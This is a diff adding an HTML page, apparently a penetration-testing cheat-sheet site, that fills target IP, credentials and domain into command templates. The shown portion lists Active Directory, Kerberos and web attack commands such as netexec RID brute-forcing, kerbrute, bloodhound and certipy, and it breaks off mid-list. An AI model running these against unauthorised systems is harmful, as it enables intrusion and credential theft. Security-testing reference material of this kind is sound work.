@@ -1,0 +1,1084 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title id="page-title">scripts</title>
+    <style>
+        :root {
+            /* Default Theme Variables */
+            --theme-bg: black;
+            --theme-text: white;
+            --theme-card: black;
+            --theme-card-text: white;
+            --theme-border: rgba(255, 255, 255, 0.2);
+        }
+
+        body {
+            margin: 0;
+            font-family: monospace;
+            background-color: var(--theme-bg);
+            color: var(--theme-text);
+            padding: 1rem;
+            transition: background-color 0.3s, color 0.3s;
+        }
+        @media (min-width: 768px) {
+            body {
+                padding: 2rem;
+            }
+        }
+
+        header {
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            border-bottom: 1px solid var(--theme-border);
+            padding-bottom: 1rem;
+            margin-bottom: 2rem;
+        }
+        header h1 {
+            font-size: 1.5rem;
+            font-weight: bold;
+            margin: 0;
+        }
+        header nav {
+            display: none; /* Hidden on small screens */
+            margin-left: auto; /* Push to the right */
+            margin-right: 1.5rem; /* Space before dropdown */
+        }
+        @media (min-width: 768px) {
+            header nav {
+                display: flex;
+                gap: 1.5rem;
+                font-size: 0.875rem;
+            }
+        }
+        header nav a {
+            color: var(--theme-text);
+            text-decoration: none;
+        }
+        header nav a:hover {
+            color: rgba(255, 255, 255, 0.6);
+        }
+
+        .theme-selector-container {
+            position: relative;
+        }
+        #theme-selector {
+            padding: 0.5rem 1rem;
+            border-radius: 0.25rem;
+            background-color: var(--theme-card);
+            color: var(--theme-card-text);
+            border: 1px solid var(--theme-border);
+            cursor: pointer;
+            appearance: none; /* Remove default select arrow */
+            -webkit-appearance: none;
+            -moz-appearance: none;
+            background-image: url('data:image/svg+xml;utf8,<svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-chevron-down"><path d="m6 9 6 6 6-6"></path></svg>');
+            background-repeat: no-repeat;
+            background-position: right 0.5rem center;
+            background-size: 1rem;
+            padding-right: 2rem; /* Make space for the custom arrow */
+        }
+        #theme-selector:hover {
+            background-color: rgba(255, 255, 255, 0.05);
+        }
+
+        .main-grid {
+            display: grid;
+            grid-template-columns: 1fr;
+            gap: 2rem;
+        }
+        @media (min-width: 1024px) {
+            .main-grid {
+                grid-template-columns: 1fr 2fr;
+            }
+        }
+
+        .page-section {
+            display: none; /* Hidden by default */
+        }
+        .page-section.active {
+            display: block;
+        }
+
+        .input-section {
+            display: flex;
+            flex-direction: column;
+            gap: 1rem;
+        }
+        .input-group {
+            display: flex;
+            align-items: center;
+            border: 1px solid var(--theme-border);
+            padding: 0.5rem;
+        }
+        .input-group label {
+            width: 6rem; /* Fixed width for labels */
+            font-size: 0.875rem;
+            flex-shrink: 0;
+        }
+        .input-group input {
+            flex: 1;
+            background-color: var(--theme-card);
+            border: none;
+            color: var(--theme-card-text);
+            padding: 0.25rem 0.5rem;
+            outline: none;
+        }
+        .input-group input::placeholder {
+            color: rgba(255, 255, 255, 0.5);
+        }
+
+        .tabs-list {
+            display: grid;
+            grid-template-columns: repeat(2, 1fr);
+            width: 100%;
+            background-color: var(--theme-card);
+            border: 1px solid var(--theme-border);
+        }
+        @media (min-width: 768px) {
+            .tabs-list {
+                grid-template-columns: repeat(5, 1fr);
+            }
+        }
+        .tabs-trigger {
+            padding: 0.75rem 1rem;
+            color: var(--theme-card-text);
+            opacity: 0.7;
+            cursor: pointer;
+            border-right: 1px solid var(--theme-border);
+            text-align: center;
+            white-space: nowrap;
+            overflow: hidden;
+            text-overflow: ellipsis;
+        }
+        .tabs-trigger:last-child {
+            border-right: none;
+        }
+        .tabs-trigger.active {
+            background-color: rgba(255, 255, 255, 0.1);
+            opacity: 1;
+        }
+        .tabs-trigger:hover {
+            opacity: 1;
+        }
+
+        .checkbox-group {
+            display: flex;
+            flex-wrap: wrap;
+            gap: 1rem;
+            padding-top: 1rem;
+            padding-bottom: 1rem;
+        }
+        .checkbox-item {
+            display: flex;
+            align-items: center;
+            gap: 0.5rem;
+        }
+        .checkbox-item input[type="checkbox"] {
+            appearance: none;
+            width: 1rem;
+            height: 1rem;
+            border: 1px solid var(--theme-border);
+            background-color: var(--theme-card);
+            cursor: pointer;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+        .checkbox-item input[type="checkbox"]:checked {
+            background-color: var(--theme-text);
+            color: var(--theme-bg); /* For the checkmark */
+        }
+        .checkbox-item input[type="checkbox"]:checked::before {
+            content: '✓'; /* Simple checkmark */
+            color: var(--theme-bg);
+            font-size: 0.75rem;
+        }
+        .checkbox-item label {
+            font-size: 0.875rem;
+            font-weight: normal;
+            cursor: pointer;
+        }
+
+        .command-list {
+            border: 1px solid var(--theme-border);
+            padding: 1rem;
+            display: flex;
+            flex-direction: column;
+            gap: 0.5rem;
+        }
+        .command-item {
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            border: 1px solid var(--theme-border);
+            padding: 0.5rem;
+        }
+        .command-text {
+            font-size: 0.875rem;
+            word-break: break-all;
+            padding-right: 0.5rem;
+            flex-grow: 1;
+        }
+        .copy-button {
+            margin-left: auto;
+            flex-shrink: 0;
+            background-color: var(--theme-card);
+            color: var(--theme-card-text);
+            border: 1px solid var(--theme-border);
+            padding: 0.25rem 0.5rem;
+            font-size: 0.75rem;
+            cursor: pointer;
+        }
+        .copy-button:hover {
+            background-color: rgba(255, 255, 255, 0.05);
+        }
+        .no-commands {
+            text-align: center;
+            color: rgba(255, 255, 255, 0.5);
+            padding: 2rem 0;
+        }
+
+        /* Basic Toast Notification */
+        .toast-container {
+            position: fixed;
+            bottom: 1rem;
+            right: 1rem;
+            z-index: 1000;
+            display: flex;
+            flex-direction: column;
+            gap: 0.5rem;
+        }
+        .toast {
+            background-color: #333;
+            color: white;
+            padding: 0.75rem 1rem;
+            border-radius: 0.25rem;
+            box-shadow: 0 2px 10px rgba(0, 0, 0, 0.3);
+            opacity: 0;
+            transition: opacity 0.3s ease-in-out;
+        }
+        .toast.show {
+            opacity: 1;
+        }
+
+        /* Glitch Theme Specific Styles */
+        .glitch-text {
+            animation: glitch 1s linear infinite;
+        }
+
+        @keyframes glitch {
+            0% { text-shadow: 0.05em 0 0 var(--glitch-color1), -0.03em -0.04em 0 var(--glitch-color2), 0.02em 0.03em 0 var(--glitch-color3); }
+            15% { text-shadow: 0.05em 0 0 var(--glitch-color1), -0.03em -0.04em 0 var(--glitch-color2), 0.02em 0.03em 0 var(--glitch-color3); }
+            16% { text-shadow: -0.05em -0.02em 0 var(--glitch-color1), 0.02em 0.03em 0 var(--glitch-color2), -0.04em 0.01em 0 var(--glitch-color3); }
+            18% { text-shadow: -0.05em -0.02em 0 var(--glitch-color1), 0.02em 0.03em 0 var(--glitch-color2), -0.04em 0.01em 0 var(--glitch-color3); }
+            19% { text-shadow: 0.01em 0.04em 0 var(--glitch-color1), -0.02em -0.01em 0 var(--glitch-color2), 0.04em -0.03em 0 var(--glitch-color3); }
+            20% { text-shadow: 0.01em 0.04em 0 var(--glitch-color1), -0.02em -0.01em 0 var(--glitch-color2), 0.04em -0.03em 0 var(--glitch-color3); }
+            21% { text-shadow: 0.05em 0 0 var(--glitch-color1), -0.03em -0.04em 0 var(--glitch-color2), 0.02em 0.03em 0 var(--glitch-color3); }
+            22% { text-shadow: 0.05em 0 0 var(--glitch-color1), -0.03em -0.04em 0 var(--glitch-color2), 0.02em 0.03em 0 var(--glitch-color3); }
+            23% { text-shadow: -0.05em -0.02em 0 var(--glitch-color1), 0.02em 0.03em 0 var(--glitch-color2), -0.04em 0.01em 0 var(--glitch-color3); }
+            24% { text-shadow: -0.05em -0.02em 0 var(--glitch-color1), 0.02em 0.03em 0 var(--glitch-color2), -0.04em 0.01em 0 var(--glitch-color3); }
+            25% { text-shadow: 0.01em 0.04em 0 var(--glitch-color1), -0.02em -0.01em 0 var(--glitch-color2), 0.04em -0.03em 0 var(--glitch-color3); }
+            26% { text-shadow: 0.01em 0.04em 0 var(--glitch-color1), -0.02em -0.01em 0 var(--glitch-color2), 0.04em -0.03em 0 var(--glitch-color3); }
+            27% { text-shadow: 0.05em 0 0 var(--glitch-color1), -0.03em -0.04em 0 var(--glitch-color2), 0.02em 0.03em 0 var(--glitch-color3); }
+            28% { text-shadow: 0.05em 0 0 var(--glitch-color1), -0.03em -0.04em 0 var(--glitch-color2), 0.02em 0.03em 0 var(--glitch-color3); }
+            29% { text-shadow: -0.05em -0.02em 0 var(--glitch-color1), 0.02em 0.03em 0 var(--glitch-color2), -0.04em 0.01em 0 var(--glitch-color3); }
+            30% { text-shadow: -0.05em -0.02em 0 var(--glitch-color1), 0.02em 0.03em 0 var(--glitch-color2), -0.04em 0.01em 0 var(--glitch-color3); }
+            31% { text-shadow: 0.01em 0.04em 0 var(--glitch-color1), -0.02em -0.01em 0 var(--glitch-color2), 0.04em -0.03em 0 var(--glitch-color3); }
+            32% { text-shadow: 0.01em 0.04em 0 var(--glitch-color1), -0.02em -0.01em 0 var(--glitch-color2), 0.04em -0.03em 0 var(--glitch-color3); }
+            33% { text-shadow: 0.05em 0 0 var(--glitch-color1), -0.03em -0.04em 0 var(--glitch-color2), 0.02em 0.03em 0 var(--glitch-color3); }
+            34% { text-shadow: 0.05em 0 0 var(--glitch-color1), -0.03em -0.04em 0 var(--glitch-color2), 0.02em 0.03em 0 var(--glitch-color3); }
+            35% { text-shadow: -0.05em -0.02em 0 var(--glitch-color1), 0.02em 0.03em 0 var(--glitch-color2), -0.04em 0.01em 0 var(--glitch-color3); }
+            36% { text-shadow: -0.05em -0.02em 0 var(--glitch-color1), 0.02em 0.03em 0 var(--glitch-color2), -0.04em 0.01em 0 var(--glitch-color3); }
+            37% { text-shadow: 0.01em 0.04em 0 var(--glitch-color1), -0.02em -0.01em 0 var(--glitch-color2), 0.04em -0.03em 0 var(--glitch-color3); }
+            38% { text-shadow: 0.01em 0.04em 0 var(--glitch-color1), -0.02em -0.01em 0 var(--glitch-color2), 0.04em -0.03em 0 var(--glitch-color3); }
+            39% { text-shadow: 0.05em 0 0 var(--glitch-color1), -0.03em -0.04em 0 var(--glitch-color2), 0.02em 0.03em 0 var(--glitch-color3); }
+            40% { text-shadow: 0.05em 0 0 var(--glitch-color1), -0.03em -0.04em 0 var(--glitch-color2), 0.02em 0.03em 0 var(--glitch-color3); }
+            41% { text-shadow: -0.05em -0.02em 0 var(--glitch-color1), 0.02em 0.03em 0 var(--glitch-color2), -0.04em 0.01em 0 var(--glitch-color3); }
+            42% { text-shadow: -0.05em -0.02em 0 var(--glitch-color1), 0.02em 0.03em 0 var(--glitch-color2), -0.04em 0.01em 0 var(--glitch-color3); }
+            43% { text-shadow: 0.01em 0.04em 0 var(--glitch-color1), -0.02em -0.01em 0 var(--glitch-color2), 0.04em -0.03em 0 var(--glitch-color3); }
+            44% { text-shadow: 0.01em 0.04em 0 var(--glitch-color1), -0.02em -0.01em 0 var(--glitch-color2), 0.04em -0.03em 0 var(--glitch-color3); }
+            45% { text-shadow: 0.05em 0 0 var(--glitch-color1), -0.03em -0.04em 0 var(--glitch-color2), 0.02em 0.03em 0 var(--glitch-color3); }
+            46% { text-shadow: 0.05em 0 0 var(--glitch-color1), -0.03em -0.04em 0 var(--glitch-color2), 0.02em 0.03em 0 var(--glitch-color3); }
+            47% { text-shadow: -0.05em -0.02em 0 var(--glitch-color1), 0.02em 0.03em 0 var(--glitch-color2), -0.04em 0.01em 0 var(--glitch-color3); }
+            48% { text-shadow: -0.05em -0.02em 0 var(--glitch-color1), 0.02em 0.03em 0 var(--glitch-color2), -0.04em 0.01em 0 var(--glitch-color3); }
+            49% { text-shadow: 0.01em 0.04em 0 var(--glitch-color1), -0.02em -0.01em 0 var(--glitch-color2), 0.04em -0.03em 0 var(--glitch-color3); }
+            50% { text-shadow: 0.01em 0.04em 0 var(--glitch-color1), -0.02em -0.01em 0 var(--glitch-color2), 0.04em -0.03em 0 var(--glitch-color3); }
+            51% { text-shadow: 0.05em 0 0 var(--glitch-color1), -0.03em -0.04em 0 var(--glitch-color2), 0.02em 0.03em 0 var(--glitch-color3); }
+            52% { text-shadow: 0.05em 0 0 var(--glitch-color1), -0.03em -0.04em 0 var(--glitch-color2), 0.02em 0.03em 0 var(--glitch-color3); }
+            53% { text-shadow: -0.05em -0.02em 0 var(--glitch-color1), 0.02em 0.03em 0 var(--glitch-color2), -0.04em 0.01em 0 var(--glitch-color3); }
+            54% { text-shadow: -0.05em -0.02em 0 var(--glitch-color1), 0.02em 0.03em 0 var(--glitch-color2), -0.04em 0.01em 0 var(--glitch-color3); }
+            55% { text-shadow: 0.01em 0.04em 0 var(--glitch-color1), -0.02em -0.01em 0 var(--glitch-color2), 0.04em -0.03em 0 var(--glitch-color3); }
+            56% { text-shadow: 0.01em 0.04em 0 var(--glitch-color1), -0.02em -0.01em 0 var(--glitch-color2), 0.04em -0.03em 0 var(--glitch-color3); }
+            57% { text-shadow: 0.05em 0 0 var(--glitch-color1), -0.03em -0.04em 0 var(--glitch-color2), 0.02em 0.03em 0 var(--glitch-color3); }
+            58% { text-shadow: 0.05em 0 0 var(--glitch-color1), -0.03em -0.04em 0 var(--glitch-color2), 0.02em 0.03em 0 var(--glitch-color3); }
+            59% { text-shadow: -0.05em -0.02em 0 var(--glitch-color1), 0.02em 0.03em 0 var(--glitch-color2), -0.04em 0.01em 0 var(--glitch-color3); }
+            60% { text-shadow: -0.05em -0.02em 0 var(--glitch-color1), 0.02em 0.03em 0 var(--glitch-color2), -0.04em 0.01em 0 var(--glitch-color3); }
+            61% { text-shadow: 0.01em 0.04em 0 var(--glitch-color1), -0.02em -0.01em 0 var(--glitch-color2), 0.04em -0.03em 0 var(--glitch-color3); }
+            62% { text-shadow: 0.01em 0.04em 0 var(--glitch-color1), -0.02em -0.01em 0 var(--glitch-color2), 0.04em -0.03em 0 var(--glitch-color3); }
+            63% { text-shadow: 0.05em 0 0 var(--glitch-color1), -0.03em -0.04em 0 var(--glitch-color2), 0.02em 0.03em 0 var(--glitch-color3); }
+            64% { text-shadow: 0.05em 0 0 var(--glitch-color1), -0.03em -0.04em 0 var(--glitch-color2), 0.02em 0.03em 0 var(--glitch-color3); }
+            65% { text-shadow: -0.05em -0.02em 0 var(--glitch-color1), 0.02em 0.03em 0 var(--glitch-color2), -0.04em 0.01em 0 var(--glitch-color3); }
+            66% { text-shadow: -0.05em -0.02em 0 var(--glitch-color1), 0.02em 0.03em 0 var(--glitch-color2), -0.04em 0.01em 0 var(--glitch-color3); }
+            67% { text-shadow: 0.01em 0.04em 0 var(--glitch-color1), -0.02em -0.01em 0 var(--glitch-color2), 0.04em -0.03em 0 var(--glitch-color3); }
+            68% { text-shadow: 0.01em 0.04em 0 var(--glitch-color1), -0.02em -0.01em 0 var(--glitch-color2), 0.04em -0.03em 0 var(--glitch-color3); }
+            69% { text-shadow: 0.05em 0 0 var(--glitch-color1), -0.03em -0.04em 0 var(--glitch-color2), 0.02em 0.03em 0 var(--glitch-color3); }
+            70% { text-shadow: 0.05em 0 0 var(--glitch-color1), -0.03em -0.04em 0 var(--glitch-color2), 0.02em 0.03em 0 var(--glitch-color3); }
+            71% { text-shadow: -0.05em -0.02em 0 var(--glitch-color1), 0.02em 0.03em 0 var(--glitch-color2), -0.04em 0.01em 0 var(--glitch-color3); }
+            72% { text-shadow: -0.05em -0.02em 0 var(--glitch-color1), 0.02em 0.03em 0 var(--glitch-color2), -0.04em 0.01em 0 var(--glitch-color3); }
+            73% { text-shadow: 0.01em 0.04em 0 var(--glitch-color1), -0.02em -0.01em 0 var(--glitch-color2), 0.04em -0.03em 0 var(--glitch-color3); }
+            74% { text-shadow: 0.01em 0.04em 0 var(--glitch-color1), -0.02em -0.01em 0 var(--glitch-color2), 0.04em -0.03em 0 var(--glitch-color3); }
+            75% { text-shadow: 0.05em 0 0 var(--glitch-color1), -0.03em -0.04em 0 var(--glitch-color2), 0.02em 0.03em 0 var(--glitch-color3); }
+            76% { text-shadow: 0.05em 0 0 var(--glitch-color1), -0.03em -0.04em 0 var(--glitch-color2), 0.02em 0.03em 0 var(--glitch-color3); }
+            77% { text-shadow: -0.05em -0.02em 0 var(--glitch-color1), 0.02em 0.03em 0 var(--glitch-color2), -0.04em 0.01em 0 var(--glitch-color3); }
+            78% { text-shadow: -0.05em -0.02em 0 var(--glitch-color1), 0.02em 0.03em 0 var(--glitch-color2), -0.04em 0.01em 0 var(--glitch-color3); }
+            79% { text-shadow: 0.01em 0.04em 0 var(--glitch-color1), -0.02em -0.01em 0 var(--glitch-color2), 0.04em -0.03em 0 var(--glitch-color3); }
+            80% { text-shadow: 0.01em 0.04em 0 var(--glitch-color1), -0.02em -0.01em 0 var(--glitch-color2), 0.04em -0.03em 0 var(--glitch-color3); }
+            81% { text-shadow: 0.05em 0 0 var(--glitch-color1), -0.03em -0.04em 0 var(--glitch-color2), 0.02em 0.03em 0 var(--glitch-color3); }
+            82% { text-shadow: 0.05em 0 0 var(--glitch-color1), -0.03em -0.04em 0 var(--glitch-color2), 0.02em 0.03em 0 var(--glitch-color3); }
+            83% { text-shadow: -0.05em -0.02em 0 var(--glitch-color1), 0.02em 0.03em 0 var(--glitch-color2), -0.04em 0.01em 0 var(--glitch-color3); }
+            84% { text-shadow: -0.05em -0.02em 0 var(--glitch-color1), 0.02em 0.03em 0 var(--glitch-color2), -0.04em 0.01em 0 var(--glitch-color3); }
+            85% { text-shadow: 0.01em 0.04em 0 var(--glitch-color1), -0.02em -0.01em 0 var(--glitch-color2), 0.04em -0.03em 0 var(--glitch-color3); }
+            86% { text-shadow: 0.01em 0.04em 0 var(--glitch-color1), -0.02em -0.01em 0 var(--glitch-color2), 0.04em -0.03em 0 var(--glitch-color3); }
+            87% { text-shadow: 0.05em 0 0 var(--glitch-color1), -0.03em -0.04em 0 var(--glitch-color2), 0.02em 0.03em 0 var(--glitch-color3); }
+            88% { text-shadow: 0.05em 0 0 var(--glitch-color1), -0.03em -0.04em 0 var(--glitch-color2), 0.02em 0.03em 0 var(--glitch-color3); }
+            89% { text-shadow: -0.05em -0.02em 0 var(--glitch-color1), 0.02em 0.03em 0 var(--glitch-color2), -0.04em 0.01em 0 var(--glitch-color3); }
+            90% { text-shadow: -0.05em -0.02em 0 var(--glitch-color1), 0.02em 0.03em 0 var(--glitch-color2), -0.04em 0.01em 0 var(--glitch-color3); }
+            91% { text-shadow: 0.01em 0.04em 0 var(--glitch-color1), -0.02em -0.01em 0 var(--glitch-color2), 0.04em -0.03em 0 var(--glitch-color3); }
+            92% { text-shadow: 0.01em 0.04em 0 var(--glitch-color1), -0.02em -0.01em 0 var(--glitch-color2), 0.04em -0.03em 0 var(--glitch-color3); }
+            93% { text-shadow: 0.05em 0 0 var(--glitch-color1), -0.03em -0.04em 0 var(--glitch-color2), 0.02em 0.03em 0 var(--glitch-color3); }
+            94% { text-shadow: 0.05em 0 0 var(--glitch-color1), -0.03em -0.04em 0 var(--glitch-color2), 0.02em 0.03em 0 var(--glitch-color3); }
+            95% { text-shadow: -0.05em -0.02em 0 var(--glitch-color1), 0.02em 0.03em 0 var(--glitch-color2), -0.04em 0.01em 0 var(--glitch-color3); }
+            96% { text-shadow: -0.05em -0.02em 0 var(--glitch-color1), 0.02em 0.03em 0 var(--glitch-color2), -0.04em 0.01em 0 var(--glitch-color3); }
+            97% { text-shadow: 0.01em 0.04em 0 var(--glitch-color1), -0.02em -0.01em 0 var(--glitch-color2), 0.04em -0.03em 0 var(--glitch-color3); }
+            98% { text-shadow: 0.01em 0.04em 0 var(--glitch-color1), -0.02em -0.01em 0 var(--glitch-color2), 0.04em -0.03em 0 var(--glitch-color3); }
+            99% { text-shadow: 0.05em 0 0 var(--glitch-color1), -0.03em -0.04em 0 var(--glitch-color2), 0.02em 0.03em 0 var(--glitch-color3); }
+            100% { text-shadow: 0.05em 0 0 var(--glitch-color1), -0.03em -0.04em 0 var(--glitch-color2), 0.02em 0.03em 0 var(--glitch-color3); }
+        }
+
+        /* Admin Panel Specific Styles */
+        .admin-panel {
+            background-color: var(--theme-card);
+            border: 1px solid var(--theme-border);
+            padding: 1.5rem;
+            border-radius: 0.5rem;
+            max-width: 600px;
+            margin: 2rem auto;
+        }
+        .admin-panel h2 {
+            font-size: 1.8rem;
+            margin-bottom: 1.5rem;
+            text-align: center;
+        }
+        .admin-panel form {
+            display: flex;
+            flex-direction: column;
+            gap: 1rem;
+        }
+        .admin-panel input[type="text"],
+        .admin-panel textarea {
+            background-color: var(--theme-bg);
+            border: 1px solid var(--theme-border);
+            color: var(--theme-text);
+            padding: 0.75rem;
+            border-radius: 0.25rem;
+            outline: none;
+        }
+        .admin-panel button {
+            background-color: var(--theme-text);
+            color: var(--theme-bg);
+            border: 1px solid var(--theme-border);
+            padding: 0.75rem 1.5rem;
+            border-radius: 0.25rem;
+            cursor: pointer;
+            font-weight: bold;
+            transition: background-color 0.2s, color 0.2s;
+        }
+        .admin-panel button:hover {
+            opacity: 0.9;
+        }
+        .writeups-list {
+            margin-top: 2rem;
+            border-top: 1px solid var(--theme-border);
+            padding-top: 1.5rem;
+        }
+        .writeup-item {
+            border: 1px solid var(--theme-border);
+            padding: 1rem;
+            margin-bottom: 1rem;
+            background-color: var(--theme-bg);
+            border-radius: 0.25rem;
+        }
+        .writeup-item h3 {
+            margin-top: 0;
+            margin-bottom: 0.5rem;
+            font-size: 1.2rem;
+        }
+        .writeup-item p {
+            font-size: 0.9rem;
+            line-height: 1.5;
+        }
+    </style>
+</head>
+<body>
+    <header>
+        <h1 id="main-header-title">scripts</h1>
+        <nav>
+            <a href="#" data-page="commands">COMMANDS</a>
+            <a href="#" data-page="writeups">WRITEUPS</a>
+            <a href="#" data-page="support">SUPPORT</a>
+            <a href="#" data-page="about">ABOUT</a>
+            <a href="#" data-page="login-admin">LOGIN/ADMIN</a>
+        </nav>
+        <div class="theme-selector-container">
+            <select id="theme-selector">
+                <!-- Options will be populated by JS -->
+            </select>
+        </div>
+    </header>
+
+    <div class="main-content-wrapper">
+        <!-- COMMANDS Section -->
+        <div id="commands-page" class="page-section active">
+            <div class="main-grid">
+                <!-- Left Column: Inputs -->
+                <div class="input-section">
+                    <input
+                        type="text"
+                        placeholder="Search command..."
+                        id="search-input"
+                        class="input-group input-group-single"
+                        style="background-color: var(--theme-card); border: 1px solid var(--theme-border); color: var(--theme-card-text); padding: 0.5rem 1rem; outline: none;"
+                    />
+
+                    <div style="display: flex; flex-direction: column; gap: 0.5rem;">
+                        <div class="input-group">
+                            <label for="url-input">URL</label>
+                            <input type="text" id="url-input" />
+                        </div>
+                        <div class="input-group">
+                            <label for="ip-input">IP</label>
+                            <input type="text" id="ip-input" />
+                        </div>
+                        <div class="input-group">
+                            <label for="port-input">PORT</label>
+                            <input type="text" id="port-input" />
+                        </div>
+                        <div class="input-group">
+                            <label for="user-input">USER</label>
+                            <input type="text" id="user-input" />
+                        </div>
+                        <div class="input-group">
+                            <label for="password-input">PASSWORD</label>
+                            <input type="password" id="password-input" />
+                        </div>
+                        <div class="input-group">
+                            <label for="domain-input">DOMAIN</label>
+                            <input type="text" id="domain-input" />
+                        </div>
+                        <div class="input-group">
+                            <label for="dc-domain-input">DC.DOMAIN</label>
+                            <input type="text" id="dc-domain-input" />
+                        </div>
+                    </div>
+                </div>
+
+                <!-- Right Column: Commands -->
+                <div style="display: flex; flex-direction: column; gap: 1rem;">
+                    <div class="tabs-list" id="command-tabs">
+                        <div class="tabs-trigger active" data-category="active-directory">ACTIVE DIRECTORY</div>
+                        <div class="tabs-trigger" data-category="kerberos">KERBEROS</div>
+                        <div class="tabs-trigger" data-category="web">WEB</div>
+                        <div class="tabs-trigger" data-category="usefull">USEFULL</div>
+                        <div class="tabs-trigger" data-category="revshell">REVSHELL</div>
+                    </div>
+
+                    <div class="checkbox-group">
+                        <div class="checkbox-item">
+                            <input type="checkbox" id="enumeration" data-type="enumeration" checked />
+                            <label for="enumeration">Enumeration</label>
+                        </div>
+                        <div class="checkbox-item">
+                            <input type="checkbox" id="exploitation" data-type="exploitation" checked />
+                            <label for="exploitation">Exploitation</label>
+                        </div>
+                        <div class="checkbox-item">
+                            <input type="checkbox" id="post-exploitation" data-type="post-exploitation" checked />
+                            <label for="post-exploitation">Post-Exploitation</label>
+                        </div>
+                        <div class="checkbox-item">
+                            <input type="checkbox" id="shell" data-type="shell" checked />
+                            <label for="shell">Shell</label>
+                        </div>
+                    </div>
+
+                    <!-- Command List -->
+                    <div class="command-list" id="command-output">
+                        <!-- Commands will be rendered here by JavaScript -->
+                    </div>
+                </div>
+            </div>
+        </div>
+
+        <!-- WRITEUPS Section -->
+        <div id="writeups-page" class="page-section">
+            <h2 style="text-align: center; margin-bottom: 2rem;">Writeups</h2>
+            <div id="writeups-content" class="command-list">
+                <div class="no-commands">No writeups available yet.</div>
+            </div>
+        </div>
+
+        <!-- SUPPORT Section -->
+        <div id="support-page" class="page-section">
+            <h2 style="text-align: center; margin-bottom: 2rem;">Support</h2>
+            <div class="command-list">
+                <p>For support, please contact us at support@scripts.in or visit our <a href="#" style="color: var(--theme-text); text-decoration: underline;">FAQ page</a>.</p>
+                <p>We aim to respond to all inquiries within 24-48 hours.</p>
+            </div>
+        </div>
+
+        <!-- ABOUT Section -->
+        <div id="about-page" class="page-section">
+            <h2 style="text-align: center; margin-bottom: 2rem;">About scripts</h2>
+            <div class="command-list">
+                <p>scripts is a platform dedicated to providing useful commands and resources for cybersecurity enthusiasts and professionals.</p>
+                <p>Our goal is to streamline your workflow by offering a centralized, dynamic repository of common and advanced commands across various domains like Active Directory, Kerberos, Web exploitation, and more.</p>
+                <p>Stay tuned for more updates and features!</p>
+            </div>
+        </div>
+
+        <!-- LOGIN/ADMIN Section -->
+        <div id="login-admin-page" class="page-section">
+            <div id="login-form" class="admin-panel">
+                <h2 class="glitch-text" style="--glitch-color1: #00ff00; --glitch-color2: #ff00ff; --glitch-color3: #00ffff;">ADMIN LOGIN</h2>
+                <form id="login-form-elements">
+                    <input type="text" id="login-username" placeholder="Username" required />
+                    <input type="password" id="login-password" placeholder="Password" required />
+                    <button type="submit">Login</button>
+                    <p id="login-message" style="color: red; text-align: center;"></p>
+                </form>
+            </div>
+
+            <div id="admin-panel" class="admin-panel" style="display: none;">
+                <h2 id="admin-panel-title">SCRIPTS ADMIN</h2>
+                <form id="add-writeup-form">
+                    <input type="text" id="writeup-title" placeholder="Writeup Title" required />
+                    <textarea id="writeup-content" placeholder="Writeup Content" rows="10" required></textarea>
+                    <button type="submit">Add Writeup</button>
+                </form>
+                <div class="writeups-list" id="admin-writeups-list">
+                    <h3>Existing Writeups</h3>
+                    <!-- Writeups will be rendered here -->
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <div class="toast-container" id="toast-container"></div>
+
+    <script>
+        const allCommands = [
+            { id: "nmap-scan", category: "active-directory", type: "enumeration", template: "nmap -p--open -sS --min-rate 5000 -n -Pn {{IP}} -vvv" },
+            { id: "etc-hosts", category: "active-directory", type: "enumeration", template: "echo '{{IP}} {{DC.DOMAIN}} {{DOMAIN}}' >> /etc/hosts" },
+            { id: "smbclient-list", category: "active-directory", type: "enumeration", template: "smbclient -L //{{IP}} -U {{USER}}" },
+            { id: "impacket-lookupsid", category: "active-directory", type: "enumeration", template: "impacket-lookupsid {{DOMAIN}}/{{USER}}@{{IP}}" },
+            { id: "netexec-krb5", category: "kerberos", type: "exploitation", template: "netexec smb {{IP}} --generate-krb5-file filename.conf" },
+            { id: "netexec-rid-brute", category: "active-directory", type: "exploitation", template: "netexec smb {{IP}} -u '{{USER}}' -p '{{PASSWORD}}' --rid-brute" },
+            { id: "netexec-shares", category: "active-directory", type: "enumeration", template: "netexec smb {{IP}} -u '{{USER}}' -p '{{PASSWORD}}' --shares" },
+            { id: "netexec-pass-pol", category: "active-directory", type: "enumeration", template: "netexec smb {{IP}} -u '{{USER}}' -p '{{PASSWORD}}' --pass-pol" },
+            { id: "netexec-ldap-users", category: "active-directory", type: "enumeration", template: "netexec ldap {{IP}} -u '{{USER}}' -p '{{PASSWORD}}' --users" },
+            { id: "bloodhound-python", category: "active-directory", type: "exploitation", template: "bloodhound-python -d {{DOMAIN}} -u {{USER}} -p '{{PASSWORD}}' -ns {{IP}} -c all" },
+            { id: "kerbrute-userenum", category: "kerberos", type: "enumeration", template: "kerbrute userenum --dc {{IP}} -d {{DOMAIN}} /usr/share/wordlists/seclists/Usernames/xato-net-10-million-passwords.txt" },
+            { id: "rpcclient-null", category: "active-directory", type: "enumeration", template: 'rpcclient -U "" -N {{IP}}' },
+            { id: "certipy-ad-find", category: "active-directory", type: "exploitation", template: "certipy-ad find -u {{USER}} -p '{{PASSWORD}}' -dn {{DOMAIN}} -dc-ip {{IP}} -vulnerable" },
+            { id: "dirsearch", category: "web", type: "enumeration", template: "dirsearch -u {{URL}} -e php,cgi,htm,html,md,shtm,shtml,js,txt,bak,zip,old,conf,log,pl,asp,aspx,jsp,sql,db,sqlite,mdb,tar,gz,7z,rar,json,xml,yml,yaml,ini,java,py,rb,php3,php4,php5,vuln --random-agent --recursive -R 3 -t 70 --exclude-status=404 --follow-redirects" },
+            { id: "gobuster-dir", category: "web", type: "enumeration", template: "gobuster dir -u {{URL}} -w /usr/share/wordlists/seclists/Discovery/Web-Content/directory-list-2.3-medium.txt" },
+            { id: "gobuster-vhost", category: "web", type: "enumeration", template: "gobuster vhost -u {{URL}} --append-domain -w /usr/share/wordlists/seclists/Discovery/DNS/subdomains-top1million-20000.txt" },
